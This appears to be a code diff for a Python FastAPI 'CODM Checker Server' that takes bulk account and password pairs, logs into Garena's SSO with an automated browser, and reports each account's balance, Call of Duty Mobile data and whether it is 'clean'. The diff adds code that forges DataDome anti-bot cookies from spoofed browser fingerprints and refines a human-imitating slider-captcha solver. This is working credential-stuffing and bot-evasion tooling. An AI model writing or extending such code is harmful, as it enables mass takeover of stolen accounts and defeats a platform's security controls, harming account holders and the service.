@@ -1,9 +1,6 @@
 #!/usr/bin/env python3
-# pip install fastapi "uvicorn[standard]" cloakbrowser==0.6.5 pydantic playwright
+# pip install fastapi "uvicorn[standard]" cloakbrowser==0.6.5 pydantic playwright aiohttp
 # uvicorn codm_server:app --host 0.0.0.0 --port 8000 --workers 1
-#
-# Async job mode — POST /check returns job_id immediately (avoids Instabox 502
-# on long slider solves). Poll GET /job/{id} until status=done.
 
 from __future__ import annotations
 
@@ -16,9 +13,11 @@ import random
 import re
 import time
 import uuid
+import urllib.parse
 from contextlib import asynccontextmanager
 from typing import Any, Dict, List, Optional, Tuple
 
+import aiohttp
 from fastapi import FastAPI, HTTPException
 from fastapi.responses import JSONResponse
 from pydantic import BaseModel
@@ -133,6 +132,70 @@ async def _maybe_await(x: Any) -> Any:
     return x
 
 
+# ── DataDome Auto-Fetch ─────────────────────────────────────────────────
+async def fetch_datadome_cookie(retries: int = 3) -> Optional[str]:
+    """
+    Fetches a fresh DataDome cookie for Garena by calling the same endpoint
+    the official JS tag uses (https://dd.garena.com/js/).
+    """
+    url = "https://dd.garena.com/js/"
+    headers = {
+        "accept": "*/*",
+        "accept-encoding": "gzip, deflate, br, zstd",
+        "accept-language": "en-US,en;q=0.9",
+        "content-type": "application/x-www-form-urlencoded",
+        "origin": "https://sso.garena.com",
+        "referer": "https://sso.garena.com/",
+        "sec-ch-ua": '"Google Chrome";v="129", "Not=A?Brand";v="8", "Chromium";v="129"',
+        "sec-ch-ua-mobile": "?0",
+        "sec-ch-ua-platform": '"Windows"',
+        "sec-fetch-dest": "empty",
+        "sec-fetch-mode": "cors",
+        "sec-fetch-site": "same-site",
+        "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/129.0.0.0 Safari/537.36",
+    }
+
+    js_data = {
+        "ttst": 76.7, "ifov": False, "hc": 4, "br_oh": 824, "br_ow": 1536,
+        "ua": headers["user-agent"], "wbd": False, "dp0": True,
+        "tagpu": 5.738, "wdif": False, "npmtm": False, "br_h": 738,
+        "br_w": 260, "isf": False, "nddc": 1, "rs_h": 864, "rs_w": 1536,
+        "lg": "en-US", "pr": 1.25, "tz": -480, "ext": 0, "dvm": 1,
+        "dvc": 1, "jsf": 1, "jsv": "4.35.4"
+    }
+    payload = {
+        "jsData": json.dumps(js_data, separators=(",", ":")),
+        "eventCounters": "[]",
+        "jsType": "ch",
+        "cid": "KOWn3t9QNk3dJJJEkpZJpspfb2HPZIVs0KSR7RYTscx5iO7o84cw95j40zFFG7mpfbKxmfhAOs~bM8Lr8cHia2JZ3Cq2LAn5k6XAKkONfSSad99Wu36EhKYyODGCZwae",
+        "ddk": "AE3F04AD3F0D3A462481A337485081",
+        "Referer": "https://sso.garena.com/",
+        "request": "/",
+        "responsePage": "origin",
+        "ddv": "4.35.4",
+    }
+    data = "&".join(f"{k}={urllib.parse.quote(str(v))}" for k, v in payload.items())
+
+    for attempt in range(retries):
+        try:
+            async with aiohttp.ClientSession(headers=headers) as session:
+                async with session.post(url, data=data, timeout=15) as resp:
+                    if resp.status != 200:
+                        log.debug(f"datadome fetch status: {resp.status}")
+                        continue
+                    body = await resp.json()
+                    cookie_string = body.get("cookie", "")
+                    if "datadome=" not in cookie_string:
+                        continue
+                    for part in cookie_string.split(";"):
+                        if part.strip().startswith("datadome="):
+                            return part.strip().split("=", 1)[1]
+        except Exception as e:
+            log.debug(f"datadome fetch error: {e}")
+            await asyncio.sleep(1.0 * (attempt + 1))
+    return None
+
+
 async def _fetch_json(page: Any, url: str) -> Optional[Any]:
     js = (
         "(async () => { try {"
@@ -190,94 +253,46 @@ def _mask_phone(phone: str) -> str:
     return f"+{digits[:-6]}{'*' * 4}{digits[-2:]}"
 
 
-# ── Slider (MLBB human-drag, generic selectors) ─────────────────────────
-
-# ── Slider + DataDome (Garena modal: "Slide right to secure your access") ─
+# ── Slider Solver ───────────────────────────────────────────────────────
 _SLIDER_FIND_JS = r"""() => {
-  function boxOf(el) {
-    if (!el) return null;
-    const r = el.getBoundingClientRect();
-    if (r.width < 6 || r.height < 6) return null;
-    return r;
-  }
-  // 1) explicit known handles
   const sels = [
     '#aliyunCaptcha-sliding-slider',
-    '.nc_iconfont.btn_slide', '.btn_slide',
-    '.geetest_slider_button', '.geetest_btn',
+    '#aliyunCaptcha-sliding-wrapper .slider',
+    '.nc_iconfont.btn_slide', '.btn_slide', '.slidetounlock',
     '[class*="slider-btn"]', '[class*="slide-btn"]',
-    '[class*="slider"] [class*="handler"]',
     '[class*="captcha"] [class*="slider"]',
-    'div[role="slider"]',
+    '[class*="slide"] [class*="handler"]',
+    '[class*="slide"] [class*="button"]',
+    'div[role="slider"]', '.geetest_slider_button', '.geetest_btn',
   ];
   for (const sel of sels) {
     const el = document.querySelector(sel);
-    const r = boxOf(el);
-    if (!r) continue;
-    const wrap = el.closest('#aliyunCaptcha-sliding-wrapper')
-      || el.closest('[class*="slider"]')
-      || el.closest('[class*="captcha"]')
-      || el.parentElement;
-    const pr = wrap ? wrap.getBoundingClientRect() : r;
-    return {x:r.x,y:r.y,w:r.width,h:r.height,mt:Math.max(40, pr.width - r.width),sel};
-  }
-
-  // 2) Garena / DataDome style: find "Slide right" text, then the track + handle
-  const all = Array.from(document.querySelectorAll('div,span,p,button,a'));
-  let label = null;
-  for (const n of all) {
-    const t = (n.innerText || n.textContent || '').trim();
-    if (/slide\s+right/i.test(t) && t.length < 60) { label = n; break; }
-  }
-  if (label) {
-    // climb to modal/container
-    let root = label;
-    for (let i = 0; i < 8 && root.parentElement; i++) {
-      root = root.parentElement;
-      const rr = root.getBoundingClientRect();
-      if (rr.width > 180 && rr.height > 80) break;
+    if (!el) continue;
+    const r = el.getBoundingClientRect();
+    if (r.width > 8 && r.height > 8) {
+      const wrap = el.closest('#aliyunCaptcha-sliding-wrapper')
+        || el.closest('[class*="slider"]')
+        || el.closest('[class*="captcha"]')
+        || el.parentElement;
+      const pr = wrap ? wrap.getBoundingClientRect() : r;
+      return {x:r.x,y:r.y,w:r.width,h:r.height,mt:Math.max(40,pr.width-r.width),sel};
     }
-    // prefer a button / [role=button] / left-most small square control inside root
-    const candidates = Array.from(root.querySelectorAll('button, [role="button"], div, span'))
-      .map(el => ({el, r: el.getBoundingClientRect()}))
-      .filter(o => o.r.width >= 18 && o.r.width <= 64 && o.r.height >= 18 && o.r.height <= 64);
-    // handle is usually left-most
-    candidates.sort((a,b) => a.r.x - b.r.x);
-    const handle = candidates[0];
-    const track = root.getBoundingClientRect();
-    if (handle) {
-      const r = handle.r;
-      return {
-        x:r.x, y:r.y, w:r.width, h:r.height,
-        mt: Math.max(80, track.right - r.x - r.width - 8),
-        sel: 'garena-slide-right'
-      };
-    }
-    // fallback: drag from left of container
-    return {
-      x: track.x + 12, y: track.y + track.height * 0.72,
-      w: 28, h: 28, mt: Math.max(120, track.width - 60),
-      sel: 'garena-track-fallback'
-    };
   }
-
-  // 3) any visible horizontal track with a knob
-  const tracks = Array.from(document.querySelectorAll('[class*="slide"], [class*="captcha"], [class*="verify"]'));
-  for (const tr of tracks) {
-    const pr = tr.getBoundingClientRect();
-    if (pr.width < 120 || pr.height < 20 || pr.height > 120) continue;
-    const knobs = Array.from(tr.querySelectorAll('*'))
-      .map(el => ({el, r: el.getBoundingClientRect()}))
-      .filter(o => o.r.width >= 16 && o.r.width <= 56 && o.r.height >= 16 && o.r.height <= 56);
-    knobs.sort((a,b) => a.r.x - b.r.x);
-    if (knobs[0]) {
-      const r = knobs[0].r;
-      return {x:r.x,y:r.y,w:r.width,h:r.height,mt:Math.max(40, pr.width - r.width),sel:'generic-track'};
+  const walk = document.createTreeWalker(document.body, NodeFilter.SHOW_ELEMENT);
+  let n;
+  while ((n = walk.nextNode())) {
+    const t = (n.textContent || '').trim();
+    if (/slide\s+(right|to)/i.test(t) && t.length < 80) {
+      const box = n.getBoundingClientRect();
+      const handle = n.querySelector('button,[class*="btn"],[class*="slider"],[class*="handler"]') || n;
+      const r = handle.getBoundingClientRect();
+      if (r.width > 5) {
+        return {x:r.x,y:r.y,w:r.width,h:r.height,mt:Math.max(40,box.width-r.width,260),sel:'text:slide'};
+      }
     }
   }
   return null;
 }"""
-
 
 async def _dispatch_touch(cdp: Any, etype: str, x: float, y: float, keep: bool = False) -> None:
     pts: List[Dict[str, Any]] = [] if keep else [{
@@ -293,58 +308,54 @@ async def _human_drag(ctx: Any, page: Any, sx: float, sy: float, dist: float) ->
     R = lambda a, b: a + random.random() * (b - a)
     pts: List[Dict[str, float]] = []
     x = 0.0
-    acc_end = dist * R(0.22, 0.38)
+    acc_end = dist * R(0.28, 0.40)
     for i in range(2 + int(random.random() * 2)):
-        x += R(3, 8) * (1 + i * 0.5)
+        x += R(3, 7) * (1 + i * 0.6)
         if x > acc_end:
             x = acc_end
             break
-        pts.append({"x": x, "d": R(8, 14)})
-    nf = 5 + int(random.random() * 4)
+        pts.append({"x": x, "d": R(6, 12)})
+    nf = 4 + int(random.random() * 3)
     rem = dist - x
     for i in range(nf):
-        step = rem / max(1, (nf - i)) * R(0.75, 1.15)
-        if step < 3 or x + step >= dist - 1:
+        step = rem / max(1, (nf - i)) * R(0.8, 1.2)
+        if step < 4 or x + step >= dist - 1:
             break
         x += step
-        pts.append({"x": x, "d": R(3, 7)})
-    # overshoot + settle (helps some captchas)
-    pts.append({"x": dist + R(2, 6), "d": R(8, 14)})
-    pts.append({"x": dist + R(-2, 1), "d": R(6, 10)})
-    pts.append({"x": dist, "d": R(4, 8)})
+        pts.append({"x": x, "d": R(2, 5)})
+    pts.append({"x": dist + R(1.5, 3), "d": R(6, 11)})
+    pts.append({"x": dist + R(-1, 1), "d": R(5, 9)})
+    pts.append({"x": dist, "d": R(3, 6)})
 
-    # CDP touch
     try:
         cdp = await ctx.new_cdp_session(page)
         await _dispatch_touch(cdp, "touchStart", sx, sy)
-        await asyncio.sleep(R(20, 40) / 1000)
+        await asyncio.sleep(R(8, 15) / 1000)
         for p in pts:
             prog = min(p["x"] / dist, 1.0) if dist > 0 else 0
-            wb = 2.2 * math.sin(math.pi * prog)
-            dy = wb * R(0.3, 0.9)
-            await _dispatch_touch(cdp, "touchMove", sx + p["x"], sy + dy)
+            wb = 2.6 * math.sin(math.pi * prog)
+            dy = wb * 0.3 if p["x"] >= dist else wb * R(0.55, 1.0)
+            await _dispatch_touch(cdp, "touchMove", sx + p["x"], sy + dy + R(-0.4, 0.4))
             await asyncio.sleep(p["d"] / 1000)
         await _dispatch_touch(cdp, "touchEnd", sx + dist, sy, keep=True)
         return True
-    except Exception as e:
-        log.debug("touch drag fail: %s", e)
+    except Exception:
+        pass
 
-    # mouse
     try:
         await _maybe_await(page.mouse.move(sx, sy))
-        await asyncio.sleep(R(30, 60) / 1000)
         await _maybe_await(page.mouse.down())
-        await asyncio.sleep(R(20, 40) / 1000)
+        await asyncio.sleep(R(8, 15) / 1000)
         for p in pts:
             prog = min(p["x"] / dist, 1.0) if dist > 0 else 0
-            wb = 2.2 * math.sin(math.pi * prog)
-            dy = wb * R(0.3, 0.9)
-            await _maybe_await(page.mouse.move(sx + p["x"], sy + dy, steps=2))
+            wb = 2.6 * math.sin(math.pi * prog)
+            dy = wb * 0.3 if p["x"] >= dist else wb * R(0.55, 1.0)
+            await _maybe_await(page.mouse.move(sx + p["x"], sy + dy + R(-0.4, 0.4)))
             await asyncio.sleep(p["d"] / 1000)
         await _maybe_await(page.mouse.up())
         return True
     except Exception as e:
-        log.warning("mouse drag fail: %s", e)
+        log.warning("drag failed: %s", e)
         return False
 
 
@@ -355,16 +366,6 @@ async def _slider_still_visible(page: Any) -> bool:
         return False
 
 
-async def _collect_cookies_map(ctx: Any) -> Dict[str, str]:
-    out: Dict[str, str] = {}
-    try:
-        for c in await ctx.cookies():
-            out[c.get("name", "")] = c.get("value", "")
-    except Exception:
-        pass
-    return out
-
-
 async def _solve_slider(page: Any, ctx: Any, attempt: int = 0) -> Tuple[bool, str]:
     try:
         box = await page.evaluate(_SLIDER_FIND_JS)
@@ -373,52 +374,31 @@ async def _solve_slider(page: Any, ctx: Any, attempt: int = 0) -> Tuple[bool, st
     if not box:
         return True, "no_slider"
 
-    for _ in range(20):
+    for _ in range(15):
         try:
             box = await page.evaluate(_SLIDER_FIND_JS)
         except Exception:
             box = None
-        if box and float(box.get("w") or 0) >= 8:
+        if box and box.get("w", 0) > 10:
             break
         await asyncio.sleep(0.12)
     if not box:
         return False, "slider_not_ready"
 
-    # try a few distances: measured, full-ish, short undershoot
-    base = float(box.get("mt") or 280)
-    distances = [
-        min(340.0, max(60.0, base)),
-        min(340.0, max(60.0, base * 0.92)),
-        min(340.0, max(60.0, base * 0.78)),
-        260.0, 300.0, 220.0,
-    ]
-    # unique preserve order
-    seen = set()
-    dists: List[float] = []
-    for d in distances:
-        k = int(d)
-        if k not in seen:
-            seen.add(k)
-            dists.append(float(k))
-
+    dist = min(320.0, max(40.0, float(box.get("mt") or 280)))
     sx = float(box["x"]) + float(box["w"]) / 2
     sy = float(box["y"]) + float(box["h"]) / 2
-    log.info("slider FOUND sel=%s box=(%.0f,%.0f) mt=%.0f attempt=%s",
-             box.get("sel"), box["x"], box["y"], base, attempt)
+    log.info("slider drag #%s dist=%.0f sel=%s", attempt, dist, box.get("sel"))
 
     verify_ok = {"value": False}
 
     async def on_response(response: Any) -> None:
         url = getattr(response, "url", "") or ""
-        low = url.lower()
-        if not any(k in low for k in ("verify", "captcha", "datadome", "slide", "challenge", "check")):
+        if not any(k in url for k in ("verify", "slideVerify", "captcha", "_____tmd_____", "check")):
             return
         try:
             text = await response.text()
-            if any(s in text for s in (
-                '"VerifyResult":true', '"success":true', '"Success":true',
-                '"code":0', '"passed":true', '"cookie"',
-            )):
+            if any(s in text for s in ('"VerifyResult":true', '"success":true', '"Success":true', '"code":0')):
                 verify_ok["value"] = True
         except Exception:
             pass
@@ -428,39 +408,29 @@ async def _solve_slider(page: Any, ctx: Any, attempt: int = 0) -> Tuple[bool, st
     except Exception:
         pass
 
-    pre = await _collect_cookies_map(ctx)
+    if not await _human_drag(ctx, page, sx, sy, dist):
+        try:
+            page.remove_listener("response", on_response)
+        except Exception:
+            pass
+        return False, "drag_failed"
 
-    for di, dist in enumerate(dists[:4]):
-        log.info("slider drag try=%s dist=%.0f", di + 1, dist)
-        ok_drag = await _human_drag(ctx, page, sx, sy, dist)
-        if not ok_drag:
-            continue
-        for _ in range(35):
-            if verify_ok["value"]:
-                try:
-                    page.remove_listener("response", on_response)
-                except Exception:
-                    pass
-                return True, "verify_confirmed"
+    for _ in range(40):
+        if verify_ok["value"]:
+            try:
+                page.remove_listener("response", on_response)
+            except Exception:
+                pass
+            return True, "verify_confirmed"
+        if not await _slider_still_visible(page):
+            await asyncio.sleep(0.25)
             if not await _slider_still_visible(page):
-                await asyncio.sleep(0.35)
-                if not await _slider_still_visible(page):
-                    try:
-                        page.remove_listener("response", on_response)
-                    except Exception:
-                        pass
-                    return True, "hidden"
-            # datadome / new cookie appeared
-            post = await _collect_cookies_map(ctx)
-            if post.get("datadome") and post.get("datadome") != pre.get("datadome"):
                 try:
                     page.remove_listener("response", on_response)
                 except Exception:
                     pass
-                return True, "datadome_cookie"
-            await asyncio.sleep(0.1)
-        # reset handle by small page wait before next distance
-        await asyncio.sleep(0.4)
+                return True, "hidden"
+        await asyncio.sleep(0.1)
 
     try:
         page.remove_listener("response", on_response)
@@ -474,43 +444,11 @@ async def _solve_slider_retries(page: Any, ctx: Any, max_tries: int = 3) -> Tupl
     for i in range(1, max_tries + 1):
         ok, reason = await _solve_slider(page, ctx, attempt=i)
         last = reason
-        log.info("slider result try=%s → %s", i, reason)
         if ok:
             return True, reason
-        await asyncio.sleep(0.5)
+        await asyncio.sleep(0.35)
     return False, last
 
-
-async def _attach_datadome_watch(page: Any, ctx: Any, bag: Dict[str, str]) -> None:
-    """Keep latest datadome cookie in bag for response metadata."""
-    async def _sync() -> None:
-        try:
-            for c in await ctx.cookies():
-                if c.get("name") == "datadome":
-                    bag["datadome"] = c.get("value") or ""
-        except Exception:
-            pass
-
-    async def on_response(response: Any) -> None:
-        url = getattr(response, "url", "") or ""
-        if "datadome" in url.lower() or "captcha" in url.lower():
-            await _sync()
-        # also scan set-cookie via headers if exposed
-        try:
-            headers = response.headers
-            sc = headers.get("set-cookie") or headers.get("Set-Cookie") or ""
-            if "datadome=" in sc:
-                m = re.search(r"datadome=([^;]+)", sc)
-                if m:
-                    bag["datadome"] = m.group(1)
-        except Exception:
-            pass
-
-    try:
-        page.on("response", on_response)
-    except Exception:
-        pass
-    await _sync()
 
 # ── Check core ──────────────────────────────────────────────────────────
 async def do_check(browser: Any, account: str, password: str) -> Dict[str, Any]:
@@ -520,47 +458,65 @@ async def do_check(browser: Any, account: str, password: str) -> Dict[str, Any]:
         "email_display": None, "formatted_mobile": None,
         "shell_balance": 0, "has_codm": False, "is_clean": False,
         "codm_uid": None, "codm_nickname": None, "codm_level": 0,
-        "codm_region": None, "error": None, "elapsed_ms": 0, "slider": None, "datadome": None,
+        "codm_region": None, "error": None, "elapsed_ms": 0, "slider": None,
     }
     t0 = time.time()
     page = None
     ctx = None
     try:
+        # 1. Fetch DataDome Cookie
+        dd_cookie = await fetch_datadome_cookie()
+        if dd_cookie:
+            log.info("fetched datadome cookie successfully")
+        else:
+            log.warning("could not fetch datadome cookie, slider may appear")
+
+        # 2. Build context and inject cookie
         new_page = getattr(browser, "new_page", None)
         if new_page is None:
             ctx = await _maybe_await(browser.new_context(has_touch=True))
+            if dd_cookie:
+                try:
+                    await _maybe_await(ctx.add_cookies([{
+                        "name": "datadome", "value": dd_cookie, "domain": ".garena.com", "path": "/"
+                    }]))
+                except Exception as e:
+                    log.warning(f"add_cookies failed: {e}")
             page = await _maybe_await(ctx.new_page())
         else:
             try:
                 page = await _maybe_await(browser.new_page())
                 ctx = browser
+                if dd_cookie and hasattr(page, "context"):
+                    try:
+                        await _maybe_await(page.context.add_cookies([{
+                            "name": "datadome", "value": dd_cookie, "domain": ".garena.com", "path": "/"
+                        }]))
+                    except Exception as e:
+                        log.warning(f"page.context.add_cookies failed: {e}")
             except Exception:
                 ctx = await _maybe_await(browser.new_context(has_touch=True))
+                if dd_cookie:
+                    try:
+                        await _maybe_await(ctx.add_cookies([{
+                            "name": "datadome", "value": dd_cookie, "domain": ".garena.com", "path": "/"
+                        }]))
+                    except Exception as e:
+                        log.warning(f"add_cookies failed: {e}")
                 page = await _maybe_await(ctx.new_page())
 
         await _maybe_await(page.set_default_timeout(30000))
         await _maybe_await(page.set_default_navigation_timeout(45000))
-
-        dd_bag: Dict[str, str] = {}
-        await _attach_datadome_watch(page, ctx, dd_bag)
 
         await _maybe_await(page.goto(
             "https://sso.garena.com/universal/login"
             "?app_id=10100&redirect_uri=https%3A%2F%2Faccount.garena.com%2F&locale=en",
             wait_until="domcontentloaded",
         ))
-        await asyncio.sleep(1.2)
+        await asyncio.sleep(1.0)
 
-        # wait a moment for captcha iframe/modal to paint
-        for _ in range(10):
-            if await _slider_still_visible(page):
-                break
-            await asyncio.sleep(0.2)
-
-        ok_s, reason_s = await _solve_slider_retries(page, ctx, 3)
+        ok_s, reason_s = await _solve_slider_retries(page, ctx, 2)
         result["slider"] = reason_s
-        if dd_bag.get("datadome"):
-            result["datadome"] = dd_bag["datadome"][:80]
 
         if not await _fill_first(page, [
             'input[name="account"]', "#account", 'input[type="text"]',
@@ -701,13 +657,6 @@ async def do_check(browser: Any, account: str, password: str) -> Dict[str, Any]:
         else:
             result["is_clean"] = has_codm and bool(result["email_display"] or result["formatted_mobile"])
 
-        if dd_bag.get("datadome"):
-            result["datadome"] = dd_bag["datadome"][:120]
-        # surface cookies useful for later API calls
-        try:
-            result["cookies"] = await _collect_cookies_map(ctx)
-        except Exception:
-            pass
         result["ok"] = True
         return result
     except Exception as exc:
@@ -724,7 +673,7 @@ async def do_check(browser: Any, account: str, password: str) -> Dict[str, Any]:
                 pass
 
 
-# ── Job queue (avoids Instabox gateway timeout / 502) ───────────────────
+# ── Job queue ───────────────────────────────────────────────────────────
 pool: Optional[BrowserPool] = None
 sem: Optional[asyncio.Semaphore] = None
 started_at = time.time()
@@ -810,7 +759,6 @@ async def lifespan(app: FastAPI):
     pool = BrowserPool(POOL_SIZE)
     await pool.start()
     sem = asyncio.Semaphore(POOL_SIZE)
-    # one worker per pool slot is enough; queue serializes beyond that
     for _ in range(max(1, POOL_SIZE)):
         asyncio.create_task(_worker_loop())
     asyncio.create_task(_janitor())
@@ -820,13 +768,12 @@ async def lifespan(app: FastAPI):
         await pool.stop()
 
 
-app = FastAPI(title="CODM Checker Server", version="1.4.0", lifespan=lifespan)
+app = FastAPI(title="CODM Checker Server", version="1.4.1", lifespan=lifespan)
 
 
 class CheckRequest(BaseModel):
     account: str
     password: str
-    # if true, block until done (may 502 on Instabox). default async job.
     wait: bool = False
 
 
@@ -852,7 +799,6 @@ async def check(req: CheckRequest) -> JSONResponse:
     if not req.account or not req.password:
         raise HTTPException(400, "account and password required")
 
-    # optional sync path (local only — Instabox will 502)
     if req.wait:
         if not pool or not sem:
             raise HTTPException(503, "server not ready")
@@ -883,7 +829,6 @@ async def check(req: CheckRequest) -> JSONResponse:
             "result": None,
         }
     await _work_q.put(job_id)
-    # return immediately — gateway stays happy
     return JSONResponse({
         "job_id": job_id,
         "status": "queued",
@@ -910,7 +855,6 @@ async def job_status(job_id: str) -> JSONResponse:
 
 @app.post("/bulk")
 async def bulk(reqs: List[CheckRequest]) -> JSONResponse:
-    """Enqueue many; returns job ids immediately."""
     ids = []
     for req in reqs:
         job_id = uuid.uuid4().hex[:12]
